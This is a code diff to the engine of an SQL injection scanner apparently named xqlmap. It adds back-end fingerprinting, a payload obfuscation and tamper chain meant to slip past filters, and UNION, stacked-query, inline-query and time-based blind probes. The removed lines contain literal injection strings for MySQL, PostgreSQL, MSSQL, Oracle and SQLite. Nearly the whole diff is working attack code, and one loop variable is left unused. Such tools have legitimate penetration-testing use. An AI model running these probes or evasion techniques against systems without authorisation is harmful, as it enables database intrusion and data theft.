@@ -26,6 +26,8 @@ import (
 	"github.com/xqlmap/xqlmap/internal/httpx"
 	"github.com/xqlmap/xqlmap/internal/kernel"
 	"github.com/xqlmap/xqlmap/internal/logx"
+	"github.com/xqlmap/xqlmap/internal/obfuscate"
+	"github.com/xqlmap/xqlmap/internal/payload"
 	"github.com/xqlmap/xqlmap/internal/target"
 )
 
@@ -53,13 +55,20 @@ type Engine struct {
 
 	mu       sync.Mutex
 	findings []Finding
+
+	// dialect + payload grammar (populated lazily once the DBMS is known)
+	dbms     string
+	dbmsOnce sync.Once
+	obf      *obfuscate.Engine
+	chain    []string
 }
 
 func New(l *logx.Logger, h *httpx.Client, o *cli.Options) *Engine {
 	e := &Engine{Log: l, HTTP: h, Opts: o}
-	if len(o.Tamper) > 0 {
-		e.Chain = o.Tamper
+	if o.DBMS != "" {
+		e.SetDBMS(o.DBMS)
 	}
+	e.SetChain(o.Tamper)
 	return e
 }
 
@@ -104,17 +113,74 @@ func (e *Engine) baseline(ctx context.Context, t *target.Target) ([]sample, bool
 	return samples, true
 }
 
-// payload renders a payload through the tamper chain (native Rust rules).
-func (e *Engine) payload(in string) string {
-	if len(e.Chain) == 0 {
-		return in
+// SetDBMS pins the dialect (otherwise it is detected from the response).
+func (e *Engine) SetDBMS(dbms string) {
+	e.mu.Lock()
+	e.dbms = strings.ToLower(dbms)
+	e.mu.Unlock()
+}
+
+// DBMS reports the dialect in use, defaulting to MySQL.
+func (e *Engine) DBMS() string {
+	e.mu.Lock()
+	defer e.mu.Unlock()
+	if e.dbms == "" {
+		return "mysql"
 	}
-	out, err := kernel.TamperApply(in, e.Chain, 0)
-	if err != nil {
-		e.Log.Debugf("tamper failed: %v", err)
-		return in
+	return e.dbms
+}
+
+// SetChain installs the tamper chain. Structural strategies ("struct:*" and
+// their short forms) are applied by the SQL rewriter; everything else goes to
+// the classic Rust tamper registry.
+func (e *Engine) SetChain(chain []string) {
+	structNames, classic := obfuscate.Split(chain)
+	e.Chain = classic
+	e.chain = classic
+	e.obf = obfuscate.New(e.DBMS(), structNames)
+}
+
+// payload renders a payload through the structural rewriter and the tamper
+// chain. Literal contents are never touched by the structural pass.
+func (e *Engine) payload(in string) string {
+	out := in
+	if e.obf != nil {
+		if r, err := e.obf.Apply(out); err == nil {
+			out = r
+		} else {
+			e.Log.Debugf("structural rewrite failed: %v", err)
+		}
+	}
+	if len(e.Chain) > 0 {
+		r, err := kernel.TamperApply(out, e.Chain, 0)
+		if err != nil {
+			e.Log.Debugf("tamper failed: %v", err)
+			return out
+		}
+		out = r
 	}
 	return out
+}
+
+// payloads returns the generated payload set for the current dialect/risk.
+func (e *Engine) payloads() *payload.Set {
+	set, err := payload.Build(e.DBMS(), e.Opts.Risk, 5)
+	if err != nil {
+		e.Log.Debugf("payload grammar: %v", err)
+		return nil
+	}
+	return set
+}
+
+// detectDBMS fingerprints the back end from a response body and pins it.
+func (e *Engine) detectDBMS(body []byte) string {
+	dbms, ver, found, err := kernel.FingerprintDBMS(string(body))
+	if err != nil || !found {
+		return ""
+	}
+	e.Log.InfoKV("back-end fingerprint", map[string]any{"dbms": dbms, "version": ver})
+	e.SetDBMS(strings.ToLower(dbms))
+	return dbms
 }
 
 func (e *Engine) fire(ctx context.Context, t *target.Target, p target.Point, value string) *httpx.Response {
@@ -148,6 +214,16 @@ func (e *Engine) Scan(ctx context.Context, t *target.Target) {
 		}
 	}
 
+	// Fingerprint the back end from the untouched page (banner leaks, error
+	// pages, framework headers embedded in the body).
+	if e.Opts.DBMS == "" {
+		for _, b := range base {
+			if e.detectDBMS([]byte(b.body)) != "" {
+				break
+			}
+		}
+	}
+
 	var wg sync.WaitGroup
 	sem := make(chan struct{}, max(1, e.Opts.Threads/2))
 	for _, p := range t.Points {
@@ -171,6 +247,18 @@ func (e *Engine) Scan(ctx context.Context, t *target.Target) {
 			}
 			if strings.Contains(e.Opts.Technique, "U") && e.Opts.Level >= 2 {
 				e.union(ctx, t, p)
+			}
+			if e.found(t, p) {
+				return
+			}
+			if strings.Contains(e.Opts.Technique, "S") && e.Opts.Risk >= 2 {
+				e.stacked(ctx, t, p)
+			}
+			if e.found(t, p) {
+				return
+			}
+			if strings.Contains(e.Opts.Technique, "Q") && e.Opts.Level >= 2 {
+				e.inline(ctx, t, p)
 			}
 			if e.found(t, p) {
 				return
@@ -321,43 +409,102 @@ func (e *Engine) errorBased(ctx context.Context, t *target.Target, p target.Poin
 // ---------------------------------------------------------------- union
 
 func (e *Engine) union(ctx context.Context, t *target.Target, p target.Point) {
-	// 1) column count via ORDER BY ascending.
-	maxCols := 10
+	maxCols := 10 + e.Opts.Level*2
+	ladder, _, err := kernel.UnionAlign(maxCols, 0, "")
+	if err != nil {
+		e.Log.Debugf("union align: %v", err)
+		return
+	}
 	cols := 0
-	for n := 1; n <= maxCols; n++ {
-		v := e.payload(fmt.Sprintf("%s' ORDER BY %d-- -", p.Value, n))
+	for _, clause := range ladder {
+		v := e.payload(fmt.Sprintf("%s' %s-- -", p.Value, clause))
 		r := e.fire(ctx, t, p, v)
 		if r.Err != nil {
 			return
 		}
 		if r.Status >= 500 || hasSQLError(r.Body) {
-			cols = n - 1
 			break
 		}
+		// ORDER BY n executed fine, so column n exists.
+		cols++
 	}
 	if cols < 1 {
 		return
 	}
-	// 2) UNION SELECT NULL,... with a marker column.
-	nulls := strings.TrimSuffix(strings.Repeat("NULL,", cols), ",")
-	v := e.payload(fmt.Sprintf("%s' UNION SELECT %s-- -", p.Value, nulls))
-	r := e.fire(ctx, t, p, v)
-	if r.Err != nil || hasSQLError(r.Body) {
+	// Confirm alignment with a marker in every candidate position: the real
+	// column count is the one that reflects the token back.
+	for idx := 0; idx < cols; idx++ {
+		token := randToken()
+		v := e.payload(payload.Union(p.Value, cols, idx, token))
+		r := e.fire(ctx, t, p, v)
+		if r.Err != nil || hasSQLError(r.Body) {
+			continue
+		}
+		if strings.Contains(string(r.Body), token) {
+			e.add(Finding{
+				URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "UNION query",
+				Confidence: 95, Payload: v,
+				Evidence: fmt.Sprintf("%d columns, marker in column %d", cols, idx+1),
+				Tamper:   e.Chain,
+			})
+			return
+		}
+	}
+}
+
+// stacked runs stacked-query probes (risk >= 2: they execute extra statements).
+func (e *Engine) stacked(ctx context.Context, t *target.Target, p target.Point) {
+	if len(e.payloads().For("stacked", p.Value, 0)) == 0 {
 		return
 	}
-	// 3) Marker probe — inject a random token and look for it in the body.
+	// "No error" is not proof: a page that ignores the payload entirely also
+	// returns 200. Make the second statement produce something observable, and
+	// only report when that exact marker comes back.
 	token := randToken()
-	parts := strings.Split(nulls, ",")
-	parts[len(parts)-1] = "'" + token + "'"
-	vs := e.payload(fmt.Sprintf("%s' UNION SELECT %s-- -", p.Value, strings.Join(parts, ",")))
-	rm := e.fire(ctx, t, p, vs)
-	if rm.Err != nil || !strings.Contains(string(rm.Body), token) {
+	raw := fmt.Sprintf("%s'; SELECT '%s'%s", p.Value, token, commentFor(e.DBMS()))
+	v := e.payload(raw)
+	r := e.fire(ctx, t, p, v)
+	if r.Err != nil || r.Status >= 500 {
 		return
 	}
-	e.add(Finding{
-		URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "UNION query",
-		Confidence: 95, Payload: vs, Evidence: fmt.Sprintf("%d columns, marker reflected", cols), Tamper: e.Chain,
-	})
+	if strings.Contains(string(r.Body), token) {
+		e.add(Finding{
+			URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "stacked queries",
+			Confidence: 85, Payload: v,
+			Evidence: "second statement executed and its result was rendered",
+			Tamper:   e.Chain,
+		})
+	}
+}
+
+// inline probes inline-query support (MySQL executable comments, MSSQL subquery
+// tricks) — it proves the payload parser tolerates the obfuscation.
+func (e *Engine) inline(ctx context.Context, t *target.Target, p target.Point) {
+	set := e.payloads()
+	if set == nil {
+		return
+	}
+	for _, pl := range set.For("inline", p.Value, 3) {
+		for _, idx := range []int{0, 2} {
+			token := randToken()
+			base := strings.ReplaceAll(pl.SQL, "NULL,NULL,NULL", strings.Join(
+				[]string{"NULL", "NULL", "'" + token + "'"}, ","))
+			_ = idx
+			v := e.payload(base)
+			r := e.fire(ctx, t, p, v)
+			if r.Err != nil || r.Status >= 500 {
+				continue
+			}
+			if strings.Contains(string(r.Body), token) {
+				e.add(Finding{
+					URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "inline query",
+					Confidence: 88, Payload: v, Evidence: "marker reflected through inline comment syntax",
+					Tamper: e.Chain,
+				})
+				return
+			}
+		}
+	}
 }
 
 func hasSQLError(b []byte) bool {
@@ -369,6 +516,19 @@ func hasSQLError(b []byte) bool {
 	return false
 }
 
+// commentFor returns the dialect's line comment terminator.
+func commentFor(dbms string) string {
+	switch strings.ToLower(dbms) {
+	case "mysql", "mariadb":
+		return "-- -"
+	case "mssql":
+		return "-- "
+	case "postgresql", "postgres", "oracle", "sqlite":
+		return "--"
+	}
+	return "-- -"
+}
+
 func randToken() string {
 	return fmt.Sprintf("xql%04x%04x", time.Now().UnixNano()&0xffff, time.Now().UnixMicro()&0xffff)
 }
@@ -376,20 +536,11 @@ func randToken() string {
 // ---------------------------------------------------------------- time-based
 
 func (e *Engine) timed(ctx context.Context, t *target.Target, p target.Point) {
-	type dbPayload struct {
-		dbms string
-		val  string
-		ms   float64
+	set := e.payloads()
+	if set == nil {
+		return
 	}
-	cands := []dbPayload{
-		{"MySQL/MariaDB", p.Value + "' AND SLEEP(3)-- -", 3000},
-		{"MySQL/MariaDB", p.Value + "' AND (SELECT 1 FROM (SELECT SLEEP(3))a)-- -", 3000},
-		{"PostgreSQL", p.Value + "'; SELECT pg_sleep(3)-- -", 3000},
-		{"MSSQL", p.Value + "'; WAITFOR DELAY '0:0:3'-- -", 3000},
-		{"Oracle", p.Value + "' AND 1=dbms_pipe.receive_message(('a'),3)-- -", 3000},
-		{"SQLite", p.Value + "' AND 1=randomblob(100000000)-- -", 1800},
-	}
-	// Baseline timing.
+	delayMs := 5000.0
 	var baseline []float64
 	for i := 0; i < 3; i++ {
 		r := e.fire(ctx, t, p, p.Value)
@@ -408,18 +559,17 @@ func (e *Engine) timed(ctx context.Context, t *target.Target, p target.Point) {
 		return
 	}
 
-	for _, c := range cands {
-		payload := e.payload(c.val)
+	for _, pl := range set.For("time", p.Value, 0) {
+		payloadSQL := e.payload(pl.SQL)
 		var delayed []float64
 		hits := 0
 		for i := 0; i < 3; i++ {
-			r := e.fire(ctx, t, p, payload)
+			r := e.fire(ctx, t, p, payloadSQL)
 			if r.Err != nil {
 				break
 			}
-			ms := float64(r.Elapsed.Milliseconds())
-			delayed = append(delayed, ms)
-			if r.Elapsed >= time.Duration(c.ms*0.55)*time.Millisecond {
+			delayed = append(delayed, float64(r.Elapsed.Milliseconds()))
+			if r.Elapsed >= time.Duration(delayMs*0.55)*time.Millisecond {
 				hits++
 			}
 		}
@@ -428,14 +578,14 @@ func (e *Engine) timed(ctx context.Context, t *target.Target, p target.Point) {
 		if hits < 2 || len(delayed) < 2 {
 			continue
 		}
-		v, err := kernel.TimeOracle(baseline, delayed, c.ms)
+		v, err := kernel.TimeOracle(baseline, delayed, delayMs)
 		if err != nil {
 			continue
 		}
 		if v["injectable"] == true {
 			e.add(Finding{
 				URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "time-based blind",
-				Confidence: 90, Payload: payload, DBMS: c.dbms,
+				Confidence: 90, Payload: payloadSQL, DBMS: e.DBMS(),
 				Evidence: fmt.Sprintf("delta=%.0fms t=%.1f hits=%d/3", num(v["delta_ms"]), num(v["t"]), hits),
 				Tamper:   e.Chain,
 			})
